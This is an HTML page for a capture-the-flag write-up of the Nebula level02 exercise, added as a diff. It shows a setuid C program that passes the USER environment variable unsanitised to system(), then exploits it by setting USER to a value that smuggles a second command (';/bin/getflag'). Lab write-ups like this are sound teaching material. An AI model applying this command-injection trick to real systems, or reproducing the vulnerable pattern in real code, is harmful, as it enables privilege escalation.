@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="en-us"><head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script>
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+   <meta name="description" content="There is a vulnerability in the below program that allows arbitrary
+programs to be executed, can you find it?
+To do this level, log in as the level02 account with the password
+level02. Files for this level can be found in /home/flag02.
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;string.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;stdio.h&gt;
+
+int main(int argc, char **argv, char **envp)
+{
+  char *buffer;
+
+  gid_t gid;
+  uid_t uid;
+
+  gid = getegid();
+  uid = geteuid();
+
+  setresgid(gid, gid, gid);
+  setresuid(uid, uid, uid);
+
+  buffer = NULL;
+
+  asprintf(&amp;buffer, &#34;/bin/echo %s is cool&#34;, getenv(&#34;USER&#34;));
+  printf(&#34;about to call system(\&#34;%s\&#34;)\n&#34;, buffer);
+
+  system(buffer);
+}
+The program is almost the same as the one in level01 but it is using an
+absolute path of the “echo” binary.  We can instead modify the contents
+of the “USER” variable.">  
+
+  <title>
+    
+      nebula level02
+    
+  </title>
+
+
+  <link rel="shortcut icon" type="image/x-icon" href="/" />
+  
+  
+  
+  <link rel="stylesheet" href="/css/main.18e297f9c7b534b566a0a070712181cc69b4f1155e1b8d1fe541304605c4f6ab7d7460a557a004bf67fd09787aef348cf619f6dd8d310362898a41b1465ddd4d.css" integrity="sha512-GOKX&#43;ce1NLVmoKBwcSGBzGm08RVeG40f5UEwRgXE9qt9dGClV6AEv2f9CXh67zSM9hn23Y0xA2KJikGxRl3dTQ==" />
+  
+</head>
+<body a="auto">
+        <main class="page-content" aria-label="Content">
+            <div class="w">
+                <div class="post-meta">
+                    <a href="/">..</a>
+
+                    <p>
+                        <time datetime="2026-02-05 18:47:00 &#43;0200 EET">
+                            2026-02-05
+                        </time>
+                    </p>
+                </div>
+
+<article>
+    <h1>nebula level02</h1>
+
+    
+
+    <p>There is a vulnerability in the below program that allows arbitrary
+programs to be executed, can you find it?</p>
+<p>To do this level, log in as the level02 account with the password
+level02. Files for this level can be found in /home/flag02.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdlib.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;unistd.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;string.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;sys/types.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">#include</span> <span style="color:#75715e">&lt;stdio.h&gt;</span><span style="color:#75715e">
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">int</span> argc, <span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>argv, <span style="color:#66d9ef">char</span> <span style="color:#f92672">**</span>envp)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>buffer;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">gid_t</span> gid;
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">uid_t</span> uid;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  gid <span style="color:#f92672">=</span> <span style="color:#a6e22e">getegid</span>();
+</span></span><span style="display:flex;"><span>  uid <span style="color:#f92672">=</span> <span style="color:#a6e22e">geteuid</span>();
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setresgid</span>(gid, gid, gid);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setresuid</span>(uid, uid, uid);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  buffer <span style="color:#f92672">=</span> NULL;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">asprintf</span>(<span style="color:#f92672">&amp;</span>buffer, <span style="color:#e6db74">&#34;/bin/echo %s is cool&#34;</span>, <span style="color:#a6e22e">getenv</span>(<span style="color:#e6db74">&#34;USER&#34;</span>));
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">printf</span>(<span style="color:#e6db74">&#34;about to call system(</span><span style="color:#ae81ff">\&#34;</span><span style="color:#e6db74">%s</span><span style="color:#ae81ff">\&#34;</span><span style="color:#e6db74">)</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>, buffer);
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">system</span>(buffer);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p>The program is almost the same as the one in level01 but it is using an
+absolute path of the “echo” binary.  We can instead modify the contents
+of the “USER” variable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>level02@nebula:/home/flag02$ USER<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;;/bin/getflag&#34;</span>
+</span></span><span style="display:flex;"><span>level02@nebula:/home/flag02$ ./flag02
+</span></span><span style="display:flex;"><span>about to call system<span style="color:#f92672">(</span><span style="color:#e6db74">&#34;/bin/echo ;/bin/getflag is cool&#34;</span><span style="color:#f92672">)</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>You have successfully executed getflag on a target account
+</span></span></code></pre></div>
+</article>
+
+            </div>
+        </main>
+    </body></html>
